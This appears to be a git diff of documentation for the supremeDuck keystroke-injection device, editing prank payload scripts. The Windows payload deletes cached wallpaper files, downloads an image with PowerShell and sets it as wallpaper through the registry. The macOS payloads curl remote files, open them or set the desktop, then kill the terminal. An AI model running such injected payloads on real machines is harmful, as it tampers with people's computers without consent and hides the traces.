@@ -46,15 +46,18 @@ exit
 ```pwsh
 GUI r
 cmd
+del %APPDATA%\Microsoft\Windows\Themes\TranscodedWallpaper /Q & 
+del %APPDATA%\Microsoft\Windows\Themes\CachedFiles\* /Q & 
 powershell "$down = New-Object System.Net.WebClient; 
-$url = 'https://raw.githubusercontent.com/michalmonday/supremeDuck/master/resources/hosted_files/wallpapers/Trollface%20-%20U%20mad.jpg'; 
+$url = 'https://raw.githubusercontent.com/michalmonday/supremeDuck/master/resources/hosted_files/wallpapers/Trollface%20-%20U%20mad.jpg' ; 
 $file = 'Trollface - U mad.jpg'; 
 $down.DownloadFile($url,$file); 
 exit;" & 
-reg add "HKEY_CURRENT_USER\Control Panel\Desktop" /v Wallpaper /t REG_SZ /d "C:\Users\%USERNAME%\Trollface - U mad.jpg" /f & RUNDLL32.EXE user32.dll,UpdatePerUserSystemParameters
-& 
+reg add "HKEY_CURRENT_USER\Control Panel\Desktop" /v Wallpaper /t REG_SZ /d "C:\Users\%USERNAME%\Trollface - U mad.jpg" /f  & 
+RUNDLL32.EXE user32.dll,UpdatePerUserSystemParameters & 
 exit
 ```
+` & gpupdate /force` could be added after deleting cached files (from %APPDATA%) to make it more reliable but it would take additional 5 seconds
 
 ### Website  
 ```pwsh
@@ -132,7 +135,7 @@ kill -9 $(ps -p $PPID -o ppid=)
 GUI SPACE
 Terminal
 curl "https://raw.githubusercontent.com/michalmonday/supremeDuck/master/resources/hosted_files/download%20and%20execute%20files/Panda%20gif.gif" -o "Panda gif.gif" && 
-open "Panda gif.gif" & 
+open "Panda gif.gif"; 
 sleep 0.5 ; 
 kill -9 $(ps -p $PPID -o ppid=)
 ```
@@ -141,7 +144,7 @@ kill -9 $(ps -p $PPID -o ppid=)
 ```bash
 GUI SPACE
 Terminal
-curl https://raw.githubusercontent.com/michalmonday/supremeDuck/master/resources/hosted_files/wallpapers/Trollface%20-%20U%20mad.jpg -o "Trollface - U mad.jpg" && 
+curl "https://raw.githubusercontent.com/michalmonday/supremeDuck/master/resources/hosted_files/wallpapers/Trollface%20-%20U%20mad.jpg" -o "Trollface - U mad.jpg" && 
 c="osascript -e 'tell application \"Finder\" to set desktop picture to POSIX file \"$HOME/Trollface - U mad.jpg\"'"; 
 eval $c; 
 sleep 0.5 ; 
